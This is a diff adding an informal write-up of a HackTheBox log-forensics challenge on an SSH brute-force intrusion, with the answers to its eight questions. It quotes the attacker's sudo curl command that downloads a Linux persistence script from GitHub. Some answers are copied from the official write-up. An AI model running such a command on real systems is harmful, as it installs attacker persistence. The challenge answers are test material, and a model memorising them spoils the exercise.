@@ -1,0 +1,47 @@
+This is a challenge available in HackTheBox named brutus...
+We are given 3 files named Auth.log utmp.py and wtmp...
+The following were the questions given...
+
+1. Analyze the auth.log. What is the IP address used by the attacker to carry out a brute force attack.
+ans) Opening the auth.log file, we can find multiple attempts of a attacker trying to log into an account.
+    We know its a brute force attack so we just need to look at multiple login failed attempts in short periods of time.
+    Searching for the line login failed or "failed" helped me locate, At the end of the code line
+    we find the IP address of the target machine.
+
+2. The bruteforce attempts were successful and attacker gained access to an
+   account on the server. What is the username of the account?
+ans) This was very easy... i searched for the term user and found the answer was "root"
+
+3. Identify the UTC timestamp when the attacker logged in manually to the server
+   and established a terminal session to carry out their objectives. The login time will
+   be different than the authentication time, and can be found in the wtmp artifact?
+ans) This was the point where i got confused. so i had to look at the official writeup.
+     and its written that we need to use cat wtmp | grep IP of target, following this gave me the answer "2024-03-06 06:32:45"
+     I honestly tried in my console but it would error out so i just skipped this and copied the ans.
+
+4. SSH Login sessions are tracked and assigned a session number upon logon. What
+   is attacker's session number for the user account from Question 2
+
+ans) The same searching the term "session" gave me that the ans was "37"
+
+5. The attacker added a new user as part of their persistence strategy on the server
+   and gave this new user account higher privileges. What is the name of this
+   account?
+ans) This one had to be done manually, while scrolling through the log i found that one user has been given sudo permissions.
+    Scrolling deep reveale that user was "cyberjunkie"
+
+6. What is the MITRE ATT&CK sub-technique ID used for persistence by creating a
+   new account?
+ans) This question was also hard for me just because i didn't remember to visit the mitre att$ck website and look at the sub tab of "create account"
+    visiting the website gave me the ID is "T1136.001"
+
+7. What time did the attacker's first SSH session end according to auth.log?
+ans) Previously we knew that the session ID was 37 so searching for that session closig was the answer... some more scrolling
+     revealed the answer is "2024-03-06 06:37:24"
+
+8. The attacker logged into their backdoor account and utilized their higher
+   privileges to download a script. What is the full command executed using sudo?
+ans) Same thing here searching the term command gave me the answer "/usr/bin/curl
+https://raw.githubusercontent.com/montysecurity/linper/main/linper.sh".
+
+The End.
